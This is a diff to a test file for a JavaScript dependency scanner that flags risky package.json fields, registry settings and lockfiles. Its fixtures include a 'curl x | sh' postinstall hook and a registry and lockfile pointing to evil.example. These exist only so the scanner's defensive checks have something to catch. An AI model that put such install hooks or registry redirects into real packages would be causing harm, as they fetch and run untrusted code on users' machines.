@@ -87,7 +87,7 @@ test("a word-like literal is not a credential, a token-like one is", () => {
 
 test("dependency rules D1-D3", () => {
   const files = new Map([
-    ["package.json", Buffer.from(JSON.stringify({ dependencies: { "@omega/core": "*", "left-pad": "1.0.0" }, scripts: { postinstall: "curl x | sh" } }))],
+    ["package.json", Buffer.from(JSON.stringify({ dependencies: { "@omega/core": "npm:@future-agi/omega-core@^1", "left-pad": "1.0.0" }, scripts: { postinstall: "curl x | sh" } }))],
     [".npmrc", Buffer.from("registry=https://evil.example/\n")],
     ["package-lock.json", Buffer.from('{"resolved": "https://evil.example/left-pad.tgz"}')],
   ]);
@@ -113,9 +113,39 @@ test("an entry's scripts are from a short list", () => {
   assert.ok(many[0].message.length < 400);
 });
 
+test("a package.json has each key once", () => {
+  const found = (text) => rulesOf(dependencyFindings(new Map([["package.json", Buffer.from(text)]])));
+  for (const text of [
+    '{"scripts":{"test":"a"},"scripts":{}}', '{"scripts":{"test":"a","test":"b"}}', '{"type":"module","\\u0074ype":"module"}',
+    '{"keywords":[{"a":1,"a":2}]}', '{"name":"a\\"}{,b","name":"c"}', '{"__proto__":{}}',
+  ]) assert.deepEqual(found(text), ["D1"], text);
+  for (const text of [
+    '{"a":{"name":1},"name":2,"b":[{"name":1},{"name":1}]}', '{"keywords":["name","name"],"name":"name"}', '{"note":"\\"name\\":1,","name":"x"}',
+    '{"config":{"proto":1}}', "[1,1]", "null",
+  ]) assert.deepEqual(found(text), [], text);
+});
+
+test("an Omega package is asked for by its published name, and an entry has no commands of its own", () => {
+  const found = (pkg) => dependencyFindings(new Map([["package.json", Buffer.from(JSON.stringify(pkg))]]));
+  const asks = (spec) => found({ dependencies: { "@omega/core": spec } });
+  for (const spec of ["npm:@future-agi/omega-core@^1", "npm:@future-agi/omega-core@1.13.2"]) assert.deepEqual(asks(spec), [], spec);
+  for (const spec of ["*", "^1", "git+https://example.com/x.git", "file:lib", "https://example.com/x.tgz", "npm:@future-agi/omega-memory@^1", "npm:other@1", 1, null]) {
+    const [item, ...rest] = asks(spec);
+    assert.deepEqual([item.rule, item.fix, rest], ["D1", 'write "@omega/core": "npm:@future-agi/omega-core@^1"', []], String(spec));
+  }
+  for (const pkg of [{ bin: "x.mjs" }, { bin: { playwright: "x.mjs" } }, { directories: { bin: "bin" } }]) assert.deepEqual(rulesOf(found(pkg)), ["D2"]);
+  assert.deepEqual(found({ directories: { doc: "docs" } }), []);
+});
+
+test("what a run has left is no part of an upload", () => {
+  const found = dependencyFindings(new Map([[".omega/runs/a.json", Buffer.from("{}")], [".omega/b.json", Buffer.from("{}")]]));
+  assert.deepEqual(found.map((item) => [item.rule, item.file]), [["D3", ".omega/runs/a.json"]]);
+  assert.deepEqual(dependencyFindings(new Map([["docs/omega.md", Buffer.from("x")]])), []);
+});
+
 test("nothing steers what npm installs beside the dependencies", () => {
   const pkg = (value) => dependencyFindings(new Map([["package.json", Buffer.from(JSON.stringify(value))]]));
-  for (const field of ["overrides", "resolutions", "workspaces", "bundleDependencies", "bundledDependencies", "pnpm", "packageManager"]) {
+  for (const field of ["overrides", "resolutions", "workspaces", "bundleDependencies", "bundledDependencies", "pnpm", "packageManager", "devEngines"]) {
     assert.deepEqual(rulesOf(pkg({ type: "module", [field]: {} })), ["D1"], field);
   }
   assert.deepEqual(pkg({ private: true, type: "module" }), []);
@@ -123,7 +153,7 @@ test("nothing steers what npm installs beside the dependencies", () => {
     for (const value of ["1", ["x@^1"], null, 1]) assert.deepEqual(rulesOf(pkg({ [field]: value })), ["D1"], `${field} ${JSON.stringify(value)}`);
     assert.deepEqual(pkg({ [field]: {} }), [], field);
   }
-  for (const lock of ["package-lock.json", "Package-Lock.json", "npm-shrinkwrap.json", "pnpm-lock.yaml", "yarn.lock", "bun.lock", ".yarnrc.yml", ".NPMRC", "pnpm-workspace.yaml", ".pnpmfile.mjs"]) {
+  for (const lock of ["package-lock.json", "Package-Lock.json", "npm-shrinkwrap.json", "pnpm-lock.yaml", "yarn.lock", "bun.lock", ".yarnrc.yml", ".NPMRC", "pnpm-workspace.yaml", ".pnpmfile.mjs", "pnpmfile.js", "package.yaml", "Package.YAML", "package.json5"]) {
     const found = dependencyFindings(new Map([[lock, Buffer.from("https://registry.npmjs.org/is-odd/-/is-odd-3.0.1.tgz")]]));
     assert.deepEqual(rulesOf(found), ["D3"], lock);
   }
